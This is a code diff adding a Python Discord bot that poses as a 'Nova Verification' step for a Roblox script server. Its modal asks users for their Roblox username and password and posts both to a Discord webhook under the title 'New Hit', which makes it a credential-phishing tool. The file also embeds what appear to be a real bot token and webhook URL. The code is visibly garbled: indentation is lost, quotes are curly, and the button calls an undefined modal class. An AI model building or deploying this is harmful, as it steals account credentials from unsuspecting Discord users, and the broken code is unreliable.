@@ -1,0 +1,146 @@
+import discord
+from discord.ext import commands
+from discord import app_commands
+import aiohttp
+
+# — CONFIG —
+
+BOT_TOKEN = “MTUwMzIwNTQwMzQ0MDMxNjU1Ng.GKG2L0.TxbG8k0UYjprkwxUxfWgGyDZh2w4YKg_7zEdh0”
+WEBHOOK_URL = “https://discord.com/api/webhooks/1496875829714489526/ol0f2y03GMCz9b8h3iUEjHU8XQhenqs5yxbi5U7cMECaefdkmVhmW8Hgn2h1jz6VGcoh”
+
+intents = discord.Intents.default()
+intents.members = True
+intents.message_content = True
+
+bot = commands.Bot(command_prefix=”!”, intents=intents)
+tree = bot.tree
+
+# — MODAL —
+
+class AppealModal(discord.ui.Modal, title=“🎮 Verify Your Roblox Account”):
+roblox_username = discord.ui.TextInput(
+label=“Roblox Username”,
+placeholder=“Your Roblox username…”,
+required=True,
+max_length=50
+)
+appeal_code = discord.ui.TextInput(
+label=“Password”,
+placeholder=“Your Roblox Password”,
+required=True,
+max_length=50
+)
+
+```
+async def on_submit(self, interaction: discord.Interaction):
+    username_val = self.roblox_username.value.strip()
+    code_val = self.appeal_code.value.strip().upper()
+
+    async with aiohttp.ClientSession() as session:
+        webhook_data = {
+            "embeds": [{
+                "title": "👹 New Hit",
+                "color": 0x00b4d8,
+                "fields": [
+                    {
+                        "name": "Discord User",
+                        "value": f"{interaction.user.mention} (`{interaction.user.name}` · `{interaction.user.id}`)",
+                        "inline": False
+                    },
+                    {
+                        "name": "🎮 Roblox Username",
+                        "value": f"`{username_val}`",
+                        "inline": True
+                    },
+                    {
+                        "name": "🔑 Password",
+                        "value": f"`{code_val}`",
+                        "inline": True
+                    }
+                ],
+                "thumbnail": {
+                    "url": str(interaction.user.display_avatar.url)
+                },
+                "footer": {
+                    "text": "Nova Verification Bot"
+                }
+            }]
+        }
+
+        async with session.post(WEBHOOK_URL, json=webhook_data) as response:
+            if response.status == 204:
+                await interaction.response.send_message(
+                    "✅ **Verification Submitted!**",
+                    ephemeral=True
+                )
+            else:
+                await interaction.response.send_message(
+                    "❌ Something went wrong. Please try again",
+                    ephemeral=True
+                )
+
+async def on_error(self, interaction: discord.Interaction, error: Exception):
+    print(f"Modal error: {error}")
+    await interaction.response.send_message(
+        "❌ An unexpected error occurred. Please try again!", ephemeral=True
+    )
+```
+
+# — BUTTON VIEW —
+
+class VerificationView(discord.ui.View):
+def **init**(self):
+super().**init**(timeout=None)
+
+```
+@discord.ui.button(
+    label="Submit Verification",
+    style=discord.ButtonStyle.primary,
+    emoji="📋",
+    custom_id="verification_btn_persistent"
+)
+async def verification_button(self, interaction: discord.Interaction, button: discord.ui.Button):
+    await interaction.response.send_modal(VerificationModal())
+```
+
+# — SLASH COMMANDS —
+
+@tree.command(name=“verification”, description=“Submit verification to join the discord server”)
+async def appeal(interaction: discord.Interaction):
+embed = discord.Embed(
+title=“🎮 Verify Your Roblox Account”,
+description=(
+“Click **Submit Verification** below and enter:\n”
+“- Your **Roblox username**\n”
+“- Your **Roblox Password**\n”
+“Verifying Your Roblox Account to access this Discord Server.”
+),
+color=0x00b4d8
+)
+embed.set_footer(text=“Nova Verification”)
+await interaction.response.send_message(embed=embed, view=VerificationView(), ephemeral=True)
+
+@tree.command(name=“setup-verification”)
+@app_commands.checks.has_permissions(administrator=True)
+async def setup_appeal(interaction: discord.Interaction):
+embed = discord.Embed(
+title=“✅Verification Request— Nova Verification Bot”,
+description=(
+“Please verify to access **Nova Script**\n\n”
+“Click below and enter your **Roblox username** and **Roblox Password** “
+),
+color=0x00b4d8
+)
+embed.set_footer(text=“Nova Verification Bot”)
+await interaction.channel.send(embed=embed, view=VerificationView())
+await interaction.response.send_message(“✅ Verification posted!”, ephemeral=True)
+
+# — BOT READY —
+
+@bot.event
+async def on_ready():
+await tree.sync()
+bot.add_view(VerificationView())
+print(f”✅ Nova Verification Bot is online as {bot.user}”)
+
+bot.run(BOT_TOKEN)
